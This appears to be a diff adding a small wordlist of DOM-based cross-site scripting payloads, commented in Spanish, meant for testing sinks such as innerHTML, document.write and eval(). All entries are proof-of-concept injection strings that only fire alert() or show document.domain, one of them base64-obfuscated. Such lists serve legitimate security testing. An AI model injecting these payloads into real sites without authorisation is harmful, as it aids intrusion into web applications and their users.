@@ -1,0 +1,17 @@
+# XSS - DOM Based
+# Payloads pensados para sinks como innerHTML, document.write,
+# location.hash, eval(), etc.
+
+#<img src=x onerror=alert(1)>
+#<script>alert(1)</script>
+javascript:alert(document.domain)
+<img src=x onerror="eval(atob('YWxlcnQoMSk='))">
+<svg><script>alert(1)</script></svg>
+<iframe src="javascript:alert(document.domain)"></iframe>
+';alert(1);//
+";alert(1);//
+\";alert(1);//
+</script><script>alert(1)</script>
+<a href="#" onclick="alert(1)">click</a>
+#" onerror="alert(1)
+?search=<img src=x onerror=alert(1)>
